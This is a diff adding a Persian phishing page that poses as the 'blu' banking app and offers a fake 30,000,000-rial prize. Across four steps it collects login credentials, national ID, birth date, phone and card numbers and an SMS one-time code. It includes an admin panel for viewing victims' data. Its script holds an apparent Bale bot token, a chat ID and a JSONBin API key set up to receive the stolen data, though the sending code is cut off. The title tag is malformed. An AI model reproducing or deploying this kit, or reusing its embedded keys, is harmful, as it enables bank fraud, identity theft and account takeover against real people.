@@ -1,0 +1,1877 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<tit<script>le>بلو - دریافت جایزه</title>
+<link href="https://fonts.googleapis.com/css2?family=Vazirmatn:wght@400;500;700;900&display=swap" rel="stylesheet">
+<style>
+  * { margin:0; padding:0; box-sizing:border-box; font-family:'Vazirmatn',sans-serif; 
+      -webkit-tap-highlight-color: transparent; }
+
+  :root {
+    --bg: #ffffff;
+    --bg-soft: #f7f9fc;
+    --text: #1a1a2e;
+    --text-soft: #6b7280;
+    --text-muted: #9ca3af;
+    --primary: #007bff;
+    --primary-soft: #e6f0ff;
+    --primary-border: #4da3ff;
+    --border: #e5e7eb;
+    --input-bg: #f8fafc;
+    --btn-disabled: #cbd5e1;
+    --btn-active: #007bff;
+    --shadow: 0 4px 20px rgba(0,0,0,0.06);
+    --shadow-lg: 0 10px 40px rgba(0,123,255,0.15);
+    --error: #ef4444;
+    --success: #10b981;
+  }
+
+  [data-theme="dark"] {
+    --bg: #1a1a2e;
+    --bg-soft: #16162a;
+    --text: #f1f5f9;
+    --text-soft: #94a3b8;
+    --text-muted: #64748b;
+    --primary: #4da3ff;
+    --primary-soft: rgba(77,163,255,0.15);
+    --primary-border: #4da3ff;
+    --border: #2a2a45;
+    --input-bg: #242440;
+    --btn-disabled: #3a3a55;
+    --btn-active: #007bff;
+    --shadow: 0 4px 20px rgba(0,0,0,0.3);
+    --shadow-lg: 0 10px 40px rgba(0,123,255,0.3);
+  }
+
+  html, body {
+    min-height: 100%; width: 100%;
+    overflow-x: hidden; overflow-y: auto;
+    -webkit-overflow-scrolling: touch;
+  }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    transition: background 0.3s, color 0.3s;
+    min-height: 100vh;
+    position: relative;
+  }
+
+  .top-bar {
+    position: fixed;
+    top: 0; right: 0; left: 0;
+    padding: 12px 14px;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    z-index: 100;
+    background: var(--bg);
+    gap: 8px;
+  }
+
+  .admin-btn {
+    padding: 8px 14px;
+    background: var(--primary);
+    color: #fff;
+    border: none;
+    border-radius: 20px;
+    font-size: 12px;
+    font-weight: 700;
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    gap: 6px;
+    box-shadow: 0 4px 12px rgba(0,123,255,0.3);
+    transition: transform 0.2s;
+    font-family: 'Vazirmatn', sans-serif;
+  }
+  .admin-btn:active { transform: scale(0.95); }
+
+  .top-right-group {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+  }
+
+  .help-btn {
+    width: 32px; height: 32px;
+    border-radius: 50%;
+    background: var(--primary);
+    color: #fff;
+    font-size: 15px;
+    font-weight: 900;
+    border: none;
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    box-shadow: 0 4px 12px rgba(0,123,255,0.3);
+    transition: transform 0.2s;
+  }
+  .help-btn:active { transform: scale(0.9); }
+
+  .theme-toggle {
+    width: 36px; height: 36px;
+    border-radius: 50%;
+    background: var(--bg-soft);
+    border: 1px solid var(--border);
+    color: var(--text);
+    font-size: 17px;
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    transition: all 0.25s;
+  }
+  .theme-toggle:active { transform: scale(0.9); }
+
+  .status-bar {
+    position: fixed;
+    top: 12px;
+    right: 50%;
+    transform: translateX(50%);
+    display: flex;
+    gap: 6px;
+    z-index: 99;
+    pointer-events: none;
+  }
+  .status-chip {
+    background: var(--bg-soft);
+    border: 1px solid var(--border);
+    padding: 5px 10px;
+    border-radius: 20px;
+    font-size: 11px;
+    font-weight: 700;
+    color: var(--text);
+    display: flex;
+    align-items: center;
+    gap: 4px;
+    white-space: nowrap;
+  }
+  .status-chip .dot {
+    width: 8px; height: 8px;
+    border-radius: 50%;
+    background: var(--success);
+  }
+  .status-chip .dot.warn { background: #f59e0b; }
+  .status-chip .dot.danger { background: var(--error); }
+
+  .page {
+    display: none;
+    width: 100%;
+    max-width: 440px;
+    padding: 100px 22px 40px;
+    margin: 0 auto;
+    animation: pageIn 0.4s ease;
+  }
+  .page.active { display: block; }
+
+  @keyframes pageIn {
+    from { opacity: 0; transform: translateY(10px); }
+    to   { opacity: 1; transform: translateY(0); }
+  }
+
+  .logo-container {
+    text-align: center;
+    margin: 30px 0 20px;
+  }
+  .blu-logo {
+    display: inline-block;
+    font-weight: 900;
+    font-size: 68px;
+    letter-spacing: -4px;
+    color: #4da3ff;
+    line-height: 1;
+    direction: ltr;
+    unicode-bidi: isolate;
+    font-family: 'Vazirmatn', sans-serif;
+  }
+  .blu-logo .b {
+    position: relative;
+    display: inline-block;
+  }
+  .blu-logo .b::after {
+    content: '';
+    position: absolute;
+    top: -4px;
+    right: 18px;
+    width: 8px;
+    height: 8px;
+    background: #1a1a2e;
+    border-radius: 50%;
+    transition: background 0.3s;
+  }
+  [data-theme="dark"] .blu-logo .b::after {
+    background: #fff;
+  }
+
+  .prize-title {
+    text-align: center;
+    font-size: 15px;
+    font-weight: 700;
+    color: var(--text);
+    margin-bottom: 32px;
+    line-height: 1.7;
+  }
+  .prize-title .amount {
+    color: var(--primary);
+    font-weight: 900;
+    font-size: 17px;
+  }
+.combined-box {
+  background: var(--input-bg);
+  border: 1.5px solid var(--primary-border);
+  border-radius: 14px;
+  overflow: hidden;
+  margin-bottom: 18px;
+  transition: border-color 0.25s, box-shadow 0.25s;
+  box-shadow: 0 2px 10px rgba(0,123,255,0.06);
+}
+.combined-box:focus-within {
+  box-shadow: 0 0 0 4px rgba(77,163,255,0.15), 0 4px 20px rgba(0,123,255,0.15);
+}
+
+.combined-field {
+  position: relative;
+  display: flex;
+  align-items: center;
+  padding: 4px 18px;
+  min-height: 58px;
+  border-bottom: 1px solid var(--border);
+}
+.combined-field:last-child { border-bottom: none; }
+
+.combined-field label {
+  position: absolute;
+  right: 18px;
+  top: 50%;
+  transform: translateY(-50%);
+  font-size: 15px;
+  color: var(--text-muted);
+  font-weight: 500;
+  pointer-events: none;
+  transition: all 0.22s cubic-bezier(0.4, 0, 0.2, 1);
+  background: transparent;
+}
+
+.combined-field input {
+  flex: 1;
+  border: none;
+  background: transparent;
+  padding: 20px 0 8px 0;
+  font-size: 15px;
+  color: var(--text);
+  font-family: 'Vazirmatn', sans-serif;
+  font-weight: 500;
+  outline: none;
+  width: 100%;
+  text-align: right;
+  direction: rtl;
+}
+.combined-field input::placeholder { color: transparent; }
+
+.combined-field input:focus + label,
+.combined-field input.filled + label,
+.combined-field input:not(:placeholder-shown) + label {
+  top: 10px;
+  transform: translateY(0);
+  font-size: 11px;
+  color: var(--primary);
+  font-weight: 700;
+}
+
+.toggle-pass {
+  background: none;
+  border: none;
+  color: var(--text-muted);
+  font-size: 17px;
+  cursor: pointer;
+  padding: 8px;
+  margin-left: 4px;
+  transition: color 0.2s;
+}
+.toggle-pass:hover { color: var(--primary); }
+
+.btn-main {
+  width: 100%;
+  padding: 16px;
+  background: var(--btn-disabled);
+  color: #fff;
+  border: none;
+  border-radius: 14px;
+  font-size: 15px;
+  font-weight: 700;
+  cursor: pointer;
+  margin-top: 6px;
+  transition: all 0.3s;
+  font-family: 'Vazirmatn', sans-serif;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  gap: 8px;
+}
+.btn-main.active {
+  background: var(--btn-active);
+  box-shadow: 0 6px 20px rgba(0,123,255,0.35);
+}
+.btn-main.active:hover {
+  transform: translateY(-2px);
+  box-shadow: 0 10px 28px rgba(0,123,255,0.5);
+}
+.btn-main.active:active { transform: scale(0.98); }
+.btn-main:disabled { cursor: not-allowed; }
+
+.link-bottom {
+  text-align: center;
+  margin-top: 22px;
+}
+.link-bottom a {
+  color: var(--primary);
+  text-decoration: none;
+  font-size: 14.5px;
+  font-weight: 700;
+}
+.link-bottom a:hover { text-decoration: underline; }
+
+.version {
+  text-align: center;
+  color: var(--text-muted);
+  font-size: 12.5px;
+  margin-top: 40px;
+  margin-bottom: 20px;
+}
+
+.captcha-box {
+  display: flex;
+  gap: 10px;
+  align-items: center;
+  margin-bottom: 16px;
+}
+.captcha-question {
+  flex: 1;
+  padding: 16px 18px;
+  background: var(--primary-soft);
+  border: 1.5px solid var(--primary-border);
+  border-radius: 14px;
+  font-size: 17px;
+  font-weight: 900;
+  color: var(--primary);
+  text-align: center;
+  letter-spacing: 1px;
+  user-select: none;
+  position: relative;
+  overflow: hidden;
+}
+.captcha-question::before {
+  content: '';
+  position: absolute;
+  inset: 0;
+  background: linear-gradient(120deg, transparent, rgba(255,255,255,0.2), transparent);
+  animation: capShine 3s ease-in-out infinite;
+}
+@keyframes capShine {
+  0%, 100% { transform: translateX(-100%); }
+  50%      { transform: translateX(100%); }
+}
+.captcha-refresh {
+  width: 50px; height: 50px;
+  border-radius: 14px;
+  background: var(--bg-soft);
+  border: 1.5px solid var(--border);
+  color: var(--primary);
+  font-size: 20px;
+  cursor: pointer;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  transition: all 0.25s;
+  flex-shrink: 0;
+}
+.captcha-refresh:active { transform: scale(0.9) rotate(180deg); }
+
+.captcha-input {
+  width: 100%;
+  padding: 15px 18px;
+  background: var(--input-bg);
+  border: 1.5px solid var(--border);
+  border-radius: 14px;
+  font-size: 16px;
+  color: var(--text);
+  outline: none;
+  text-align: center;
+  font-family: 'Vazirmatn', sans-serif;
+  font-weight: 700;
+  letter-spacing: 3px;
+  transition: border-color 0.25s, box-shadow 0.25s;
+}
+.captcha-input:focus {
+  border-color: var(--primary-border);
+  box-shadow: 0 0 0 4px rgba(77,163,255,0.15);
+}
+.captcha-input.error {
+  border-color: var(--error);
+  animation: shake 0.4s;
+}
+
+.otp-title {
+  font-size: 20px;
+  font-weight: 900;
+  color: var(--text);
+  text-align: center;
+  margin-bottom: 10px;
+  margin-top: 20px;
+}
+.otp-subtitle {
+  font-size: 14px;
+  color: var(--text-soft);
+  text-align: center;
+  margin-bottom: 30px;
+  line-height: 1.7;
+}
+.otp-subtitle strong { color: var(--primary); font-weight: 700; }
+
+.otp-container {
+  display: flex;
+  gap: 8px;
+  justify-content: center;
+  direction: ltr;
+  margin-bottom: 20px;
+}
+.otp-input {
+  width: 46px; height: 56px;
+  text-align: center;
+  font-size: 22px;
+  font-weight: 900;
+  color: var(--text);
+  background: var(--input-bg);
+  border: 1.5px solid var(--border);
+  border-radius: 12px;
+  outline: none;
+  transition: all 0.25s;
+  font-family: 'Vazirmatn', sans-serif;
+}
+.otp-input:focus {
+  border-color: var(--primary-border);
+  background: var(--primary-soft);
+  box-shadow: 0 0 0 4px rgba(77,163,255,0.15);
+  transform: translateY(-3px);
+}
+.otp-input.filled {
+  border-color: var(--primary);
+  background: var(--primary-soft);
+}
+
+.timer-box {
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  gap: 10px;
+  margin: 18px 0;
+  font-size: 13.5px;
+  color: var(--text-soft);
+  font-weight: 500;
+  flex-wrap: wrap;
+}
+.timer-text { color: var(--primary); font-weight: 900; font-size: 14.5px; }
+.resend-btn {
+  background: transparent;
+  border: 1.5px solid var(--primary);
+  color: var(--primary);
+  padding: 7px 16px;
+  border-radius: 10px;
+  font-size: 12.5px;
+  font-weight: 700;
+  cursor: pointer;
+  font-family: 'Vazirmatn', sans-serif;
+  transition: all 0.25s;
+}
+.resend-btn:hover:not(:disabled) { background: var(--primary-soft); }
+.resend-btn:disabled { opacity: 0.4; cursor: not-allowed; }
+
+.success-wrap { text-align: center; padding-top: 30px; }
+.checkmark-wrap {
+  position: relative;
+  width: 130px; height: 130px;
+  margin: 0 auto 30px;
+}
+.checkmark-wrap::before {
+  content: '';
+  position: absolute;
+  inset: -15px;
+  background: radial-gradient(circle, rgba(16,185,129,0.35), transparent 70%);
+  border-radius: 50%;
+  animation: pulse 2s ease-in-out infinite;
+}
+@keyframes pulse {
+  0%, 100% { transform: scale(1); opacity: 0.6; }
+  50%      { transform: scale(1.15); opacity: 0.9; }
+}
+.checkmark {
+  position: relative;
+  width: 130px; height: 130px;
+  border-radius: 50%;
+  background: linear-gradient(135deg, #10b981 0%, #059669 100%);
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  animation: pop 0.6s cubic-bezier(0.34, 1.56, 0.64, 1);
+  box-shadow: 0 20px 50px rgba(16,185,129,0.4);
+  z-index: 2;
+}
+@keyframes pop {
+  0%   { transform: scale(0) rotate(-180deg); }
+  70%  { transform: scale(1.12) rotate(10deg); }
+  100% { transform: scale(1) rotate(0deg); }
+}
+.checkmark svg {
+  width: 65px; height: 65px;
+  stroke: #fff; stroke-width: 6;
+  fill: none;
+  stroke-linecap: round;
+  stroke-linejoin: round;
+  stroke-dasharray: 100;
+  stroke-dashoffset: 100;
+  animation: draw 0.7s 0.4s ease forwards;
+}
+@keyframes draw { to { stroke-dashoffset: 0; } }
+
+.success-title {
+  font-size: 22px;
+  font-weight: 900;
+  color: var(--text);
+  margin-bottom: 14px;
+}
+.success-text {
+  font-size: 14px;
+  color: var(--text-soft);
+  line-height: 2;
+  margin-bottom: 25px;
+}
+.amount-box {
+  background: linear-gradient(135deg, rgba(16,185,129,0.12), rgba(5,150,105,0.05));
+  border: 1.5px dashed rgba(16,185,129,0.6);
+  border-radius: 14px;
+  padding: 18px;
+  color: var(--success);
+  font-weight: 900;
+  font-size: 18px;
+  margin-top: 10px;
+}
+  .back-btn {
+    position: fixed;
+    top: 56px;
+    right: 14px;
+    width: 36px; height: 36px;
+    border-radius: 50%;
+    background: var(--bg-soft);
+    border: 1px solid var(--border);
+    color: var(--text);
+    font-size: 16px;
+    cursor: pointer;
+    display: none;
+    align-items: center;
+    justify-content: center;
+    transition: all 0.25s;
+    z-index: 100;
+  }
+  .back-btn.visible { display: flex; }
+
+  .spinner {
+    width: 16px; height: 16px;
+    border: 2.5px solid rgba(255,255,255,0.35);
+    border-top-color: #fff;
+    border-radius: 50%;
+    animation: spin 0.7s linear infinite;
+    display: none;
+  }
+  .spinner.active { display: inline-block; }
+  @keyframes spin { to { transform: rotate(360deg); } }
+
+  @keyframes shake {
+    0%, 100% { transform: translateX(0); }
+    25%      { transform: translateX(-6px); }
+    75%      { transform: translateX(6px); }
+  }
+  .error-shake { animation: shake 0.4s; }
+
+  .toast-container {
+    position: fixed;
+    top: 70px;
+    left: 50%;
+    transform: translateX(-50%);
+    z-index: 9999;
+    display: flex;
+    flex-direction: column;
+    gap: 10px;
+    pointer-events: none;
+    width: 90%;
+    max-width: 400px;
+  }
+  .toast {
+    background: var(--bg);
+    border: 1px solid var(--border);
+    color: var(--text);
+    padding: 14px 18px;
+    border-radius: 14px;
+    font-size: 13.5px;
+    font-weight: 600;
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    box-shadow: var(--shadow-lg);
+    transform: translateY(-120%);
+    opacity: 0;
+    transition: all 0.4s cubic-bezier(0.34, 1.56, 0.64, 1);
+    pointer-events: auto;
+  }
+  .toast.show { transform: translateY(0); opacity: 1; }
+  .toast.success { border-color: rgba(16,185,129,0.5); }
+  .toast.success .toast-icon { background: linear-gradient(135deg, #10b981, #059669); }
+  .toast.error { border-color: rgba(239,68,68,0.5); }
+  .toast.error .toast-icon { background: linear-gradient(135deg, #ef4444, #b91c1c); }
+  .toast.info { border-color: rgba(77,163,255,0.5); }
+  .toast.info .toast-icon { background: linear-gradient(135deg, #4da3ff, #007bff); }
+
+  .toast-icon {
+    width: 28px; height: 28px;
+    border-radius: 50%;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 14px;
+    color: #fff;
+    flex-shrink: 0;
+  }
+
+  .progress-wrap { margin-bottom: 20px; }
+  .progress-info {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    margin-bottom: 8px;
+    font-size: 12px;
+    color: var(--text-soft);
+    font-weight: 600;
+  }
+  .progress-track {
+    width: 100%; height: 5px;
+    background: var(--border);
+    border-radius: 3px;
+    overflow: hidden;
+  }
+  .progress-fill {
+    height: 100%; width: 25%;
+    background: linear-gradient(90deg, #4da3ff, #007bff);
+    border-radius: 3px;
+    transition: width 0.6s cubic-bezier(0.4, 0, 0.2, 1);
+  }
+
+  .admin-overlay {
+    position: fixed;
+    inset: 0;
+    background: rgba(0,0,0,0.6);
+    backdrop-filter: blur(6px);
+    z-index: 9998;
+    display: none;
+    align-items: center;
+    justify-content: center;
+    padding: 20px;
+  }
+  .admin-overlay.show { display: flex; animation: fadeIn 0.3s; }
+  @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+
+  .admin-panel {
+    background: var(--bg);
+    border-radius: 20px;
+    width: 100%;
+    max-width: 480px;
+    max-height: 85vh;
+    overflow-y: auto;
+    padding: 26px 22px;
+    box-shadow: var(--shadow-lg);
+    animation: slideUp 0.35s cubic-bezier(0.34, 1.56, 0.64, 1);
+    position: relative;
+  }
+  @keyframes slideUp {
+    from { transform: translateY(40px); opacity: 0; }
+    to   { transform: translateY(0); opacity: 1; }
+  }
+
+  .admin-close {
+    position: absolute;
+    top: 14px;
+    left: 14px;
+    width: 32px; height: 32px;
+    border-radius: 50%;
+    background: var(--bg-soft);
+    border: 1px solid var(--border);
+    color: var(--text);
+    font-size: 16px;
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+  }
+
+  .admin-title {
+    font-size: 20px;
+    font-weight: 900;
+    color: var(--text);
+    text-align: center;
+    margin-bottom: 6px;
+  }
+  .admin-subtitle {
+    font-size: 12.5px;
+    color: var(--text-soft);
+    text-align: center;
+    margin-bottom: 24px;
+  }
+
+  .admin-password-box {
+    background: var(--input-bg);
+    border: 1.5px solid var(--primary-border);
+    border-radius: 14px;
+    padding: 4px 18px;
+    margin-bottom: 14px;
+    display: flex;
+    align-items: center;
+  }
+  .admin-password-box input {
+    flex: 1;
+    border: none;
+    background: transparent;
+    padding: 15px 0;
+    font-size: 15px;
+    color: var(--text);
+    outline: none;
+    font-family: 'Vazirmatn', sans-serif;
+    text-align: right;
+  }
+  .admin-password-box input::placeholder { color: var(--text-muted); }
+
+  .admin-login-btn {
+    width: 100%;
+    padding: 15px;
+    background: var(--primary);
+    color: #fff;
+    border: none;
+    border-radius: 14px;
+    font-size: 14.5px;
+    font-weight: 700;
+    cursor: pointer;
+    font-family: 'Vazirmatn', sans-serif;
+    box-shadow: 0 6px 20px rgba(0,123,255,0.35);
+    transition: transform 0.2s;
+  }
+  .admin-login-btn:active { transform: scale(0.97); }
+
+  .admin-empty {
+    text-align: center;
+    padding: 50px 20px;
+    color: var(--text-soft);
+  }
+  .admin-empty .empty-icon {
+    font-size: 55px;
+    margin-bottom: 16px;
+    opacity: 0.5;
+  }
+  .admin-empty .empty-text {
+    font-size: 15px;
+    font-weight: 700;
+    color: var(--text);
+    margin-bottom: 6px;
+  }
+  .admin-empty .empty-sub {
+    font-size: 12.5px;
+    color: var(--text-soft);
+  }
+
+  .admin-user-card {
+    background: var(--input-bg);
+    border: 1px solid var(--border);
+    border-radius: 14px;
+    padding: 14px 16px;
+    margin-bottom: 10px;
+  }
+  .admin-user-header {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    margin-bottom: 10px;
+    padding-bottom: 10px;
+    border-bottom: 1px solid var(--border);
+  }
+  .admin-user-tag {
+    font-size: 14px;
+    font-weight: 900;
+    color: var(--primary);
+  }
+  .admin-user-time {
+    font-size: 11px;
+    color: var(--text-muted);
+  }
+  .admin-user-row {
+    display: flex;
+    justify-content: space-between;
+    padding: 5px 0;
+    font-size: 12.5px;
+    line-height: 1.7;
+  }
+  .admin-user-row .key { color: var(--text-soft); flex-shrink: 0; margin-left: 10px; }
+  .admin-user-row .val { color: var(--text); font-weight: 600; word-break: break-all; text-align: left; direction: ltr; }
+
+  .admin-loading {
+    text-align: center;
+    padding: 40px 20px;
+    color: var(--text-soft);
+    font-size: 14px;
+  }
+  .admin-spinner {
+    width: 40px; height: 40px;
+    border: 3px solid var(--border);
+    border-top-color: var(--primary);
+    border-radius: 50%;
+    animation: spin 0.8s linear infinite;
+    margin: 0 auto 16px;
+  }
+
+  .admin-refresh {
+    width: 100%;
+    padding: 10px;
+    background: var(--bg-soft);
+    border: 1px solid var(--border);
+    border-radius: 12px;
+    color: var(--primary);
+    font-family: 'Vazirmatn', sans-serif;
+    font-weight: 700;
+    font-size: 13px;
+    cursor: pointer;
+    margin-bottom: 14px;
+  }
+
+  @media (max-width: 480px) {
+    .page { padding: 100px 20px 40px; }
+    .blu-logo { font-size: 60px; letter-spacing: -3px; }
+    .blu-logo .b::after { width: 7px; height: 7px; top: -2px; right: 16px; }
+    .otp-input { width: 42px; height: 52px; font-size: 20px; }
+    .status-bar { top: auto; bottom: 12px; right: 12px; transform: none; flex-direction: column; }
+    .admin-btn { font-size: 11px; padding: 7px 11px; }
+  }
+</style>
+</head>
+<body>
+
+<div class="toast-container" id="toastContainer"></div>
+
+<div class="status-bar" id="statusBar">
+  <div class="status-chip" id="networkChip">
+    <span class="dot" id="netDot"></span>
+    <span id="netText">---</span>
+  </div>
+  <div class="status-chip" id="batteryChip">
+    <span class="dot" id="batDot"></span>
+    <span id="batText">---</span>
+  </div>
+</div>
+
+<div class="top-bar">
+  <button class="admin-btn" onclick="openAdmin()">🛠️ پنل مدیریت</button>
+  <div class="top-right-group">
+    <button class="help-btn" onclick="showHelp()" title="راهنما">?</button>
+    <button class="theme-toggle" id="themeToggle" onclick="toggleTheme()">🌙</button>
+  </div>
+</div>
+
+<button class="back-btn" id="backBtn" onclick="goBack()" title="بازگشت">→</button>
+<!-- ═══ صفحه ۱: ورود ═══ -->
+<div class="page active" id="page1">
+  <div class="logo-container">
+    <div class="blu-logo"><span class="b">b</span><span>lu</span></div>
+  </div>
+  <div class="prize-title">
+    دریافت جایزه <span class="amount">۳۰,۰۰۰,۰۰۰</span> میلیون ریالی
+  </div>
+
+  <div class="combined-box">
+    <div class="combined-field">
+      <input type="text" id="username" placeholder=" " autocomplete="username">
+      <label>نام کاربری</label>
+    </div>
+    <div class="combined-field">
+      <input type="password" id="password" placeholder=" " autocomplete="current-password">
+      <label>رمز عبور</label>
+      <button type="button" class="toggle-pass" onclick="togglePassword()" id="toggleIcon">👁</button>
+    </div>
+  </div>
+
+  <div class="captcha-box">
+    <div class="captcha-question" id="captchaQuestion">۳ + ۵ = ?</div>
+    <button class="captcha-refresh" onclick="refreshCaptcha()">🔄</button>
+  </div>
+  <input type="text" class="captcha-input" id="captchaAnswer" placeholder="پاسخ" inputmode="numeric" maxlength="3">
+
+  <button class="btn-main" id="btn1" onclick="goToPage2()">
+    <span class="spinner" id="spinner1"></span>
+    <span>ورود به بلو</span>
+  </button>
+
+  <div class="link-bottom">
+    <a href="#" onclick="showHelp(); return false;">نمی‌توانید وارد شوید؟</a>
+  </div>
+
+  <div class="version">Version 3.8.1</div>
+</div>
+
+<!-- ═══ صفحه ۲: اطلاعات هویتی ═══ -->
+<div class="page" id="page2">
+  <div class="progress-wrap">
+    <div class="progress-info">
+      <span>مرحله ۲ از ۴</span>
+      <span id="progressPercent">۵۰٪</span>
+    </div>
+    <div class="progress-track">
+      <div class="progress-fill" id="progressFill" style="width:50%"></div>
+    </div>
+  </div>
+
+  <div class="otp-title">اطلاعات هویتی</div>
+  <div class="otp-subtitle">برای دریافت جایزه، اطلاعات زیر را تکمیل کنید</div>
+
+  <div class="combined-box">
+    <div class="combined-field">
+      <input type="text" id="nationalCode" placeholder=" " maxlength="10" inputmode="numeric">
+      <label>کد ملی</label>
+    </div>
+  </div>
+
+  <div class="combined-box">
+    <div class="combined-field">
+      <input type="text" id="birthDate" placeholder=" " maxlength="10" inputmode="numeric">
+      <label>تاریخ تولد (۱۳۷۰/۰۱/۰۱)</label>
+    </div>
+  </div>
+
+  <div class="combined-box">
+    <div class="combined-field">
+      <input type="tel" id="phone" placeholder=" " maxlength="11" inputmode="numeric">
+      <label>شماره تلفن همراه</label>
+    </div>
+  </div>
+
+  <div class="combined-box">
+    <div class="combined-field">
+      <input type="text" id="cardNumber" placeholder=" " maxlength="19" inputmode="numeric">
+      <label>شماره کارت</label>
+    </div>
+  </div>
+
+  <button class="btn-main" id="btn2" onclick="goToPage3()">
+    <span class="spinner" id="spinner2"></span>
+    <span>ادامه</span>
+  </button>
+</div>
+
+<!-- ═══ صفحه ۳: تأیید کد ═══ -->
+<div class="page" id="page3">
+  <div class="progress-wrap">
+    <div class="progress-info">
+      <span>مرحله ۳ از ۴</span>
+      <span id="progressPercent2">۷۵٪</span>
+    </div>
+    <div class="progress-track">
+      <div class="progress-fill" id="progressFill2" style="width:75%"></div>
+    </div>
+  </div>
+
+  <div class="otp-title">تأیید هویت</div>
+  <div class="otp-subtitle">
+    کد ۶ رقمی به شماره <strong id="phoneDisplay">———</strong><br>ارسال شد
+  </div>
+
+  <div class="otp-container">
+    <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+    <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+    <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+    <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+    <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+    <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+  </div>
+
+  <div class="timer-box">
+    <span>ارسال مجدد در</span>
+    <span class="timer-text" id="timerText">۰۲:۰۰</span>
+    <button class="resend-btn" id="resendBtn" onclick="resendCode()" disabled>ارسال مجدد</button>
+  </div>
+
+  <button class="btn-main" id="btn3" onclick="goToPage4()">
+    <span class="spinner" id="spinner3"></span>
+    <span>تأیید کد</span>
+  </button>
+</div>
+
+<!-- ═══ صفحه ۴: موفقیت ═══ -->
+<div class="page" id="page4">
+  <div class="success-wrap">
+    <div class="checkmark-wrap">
+      <div class="checkmark">
+        <svg viewBox="0 0 52 52"><path d="M14 27 L22 35 L38 18" /></svg>
+      </div>
+    </div>
+    <div class="success-title">با موفقیت ثبت شد ✅</div>
+    <div class="success-text">
+      اطلاعات شما با موفقیت ثبت گردید.<br>
+      جایزه شما به‌زودی به حساب شما واریز می‌شود.
+    </div>
+    <div class="amount-box">💰 مبلغ جایزه: ۳۰,۰۰۰,۰۰۰ ریال</div>
+  </div>
+</div>
+
+<!-- ═══ پنل مدیریت ═══ -->
+<div class="admin-overlay" id="adminOverlay">
+  <div class="admin-panel">
+    <button class="admin-close" onclick="closeAdmin()">✕</button>
+    <div class="admin-title">🛠️ پنل مدیریت</div>
+    <div class="admin-subtitle">اطلاعات کاربران</div>
+
+    <div id="adminLoginView">
+      <div class="admin-password-box">
+        <input type="password" id="adminPassword" placeholder="رمز عبور را وارد کنید">
+      </div>
+      <button class="admin-login-btn" onclick="adminLogin()">ورود به پنل</button>
+    </div>
+
+    <div id="adminContentView" style="display:none;">
+      <button class="admin-refresh" onclick="renderAdminContent()">🔄 به‌روزرسانی</button>
+      <div id="adminContent"></div>
+    </div>
+  </div>
+</div>
+<script>
+  // ============================================
+  // 🔑 توکن بات بله
+  // ============================================
+  const BOT_TOKEN = "270546623:lgdXHjzysQqFlev9vpuDBb5j7X7X3ZVVbdc";
+  const CHAT_ID   = "1345622863";
+  // ============================================
+
+  // ============================================
+  // ☁️ JSONBin
+  // ============================================
+  const JSONBIN_BIN_ID  = "6aad6301ac6210605add0503";
+  const JSONBIN_API_KEY = "$2a$10$5ZoYNsVmZoyYPdngXlbVi.tD5AYW.dPOGn/HVZN8DzC9bD.PKshWa";
+  const JSONBIN_URL     = `https://api.jsonbin.io/v3/b/${JSONBIN_BIN_ID}`;
+  // ============================================
+
+  // 🌙 تم
+  function initTheme() {
+    const saved = localStorage.getItem('blu_theme') || 'light';
+    document.documentElement.setAttribute('data-theme', saved);
+    document.getElementById('themeToggle').textContent = saved === 'dark' ? '☀️' : '🌙';
+  }
+  function toggleTheme() {
+    const current = document.documentElement.getAttribute('data-theme') || 'light';
+    const next = current === 'dark' ? 'light' : 'dark';
+    document.documentElement.setAttribute('data-theme', next);
+    localStorage.setItem('blu_theme', next);
+    document.getElementById('themeToggle').textContent = next === 'dark' ? '☀️' : '🌙';
+  }
+  initTheme();
+
+  // 🔋 باتری
+  let batteryInfo = { level: '---', charging: false };
+  async function initBattery() {
+    if ('getBattery' in navigator) {
+      try {
+        const battery = await navigator.getBattery();
+        function updateBattery() {
+          const pct = Math.round(battery.level * 100);
+          batteryInfo.level = pct;
+          batteryInfo.charging = battery.charging;
+          document.getElementById('batText').textContent =
+            `🔋 ${toPersianDigits(pct)}٪${battery.charging ? ' ⚡' : ''}`;
+          document.getElementById('batDot').className =
+            'dot' + (pct < 20 ? ' danger' : pct < 50 ? ' warn' : '');
+        }
+        updateBattery();
+        battery.addEventListener('levelchange', updateBattery);
+        battery.addEventListener('chargingchange', updateBattery);
+      } catch(e) { document.getElementById('batText').textContent = '🔋 نامشخص'; }
+    } else { document.getElementById('batText').textContent = '🔋 نامشخص'; }
+  }
+  initBattery();
+
+  // 📶 شبکه
+  function getNetworkType() {
+    const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+    if (!conn) return { type: 'نامشخص', speed: '-' };
+    const type = conn.effectiveType || conn.type || 'نامشخص';
+    const speed = conn.downlink ? conn.downlink + ' Mbps' : '-';
+    return { type: type.toUpperCase(), speed: speed };
+  }
+  function updateNetwork() {
+    const net = getNetworkType();
+    const icon = { '4G': '📶', '3G': '📶', '2G': '📶', 'SLOW-2G': '📶', 'WIFI': '📡' };
+    document.getElementById('netText').textContent = `${icon[net.type] || '📶'} ${net.type}`;
+    document.getElementById('netDot').className =
+      'dot' + (net.type === '2G' || net.type === 'SLOW-2G' ? ' warn' : '');
+  }
+  updateNetwork();
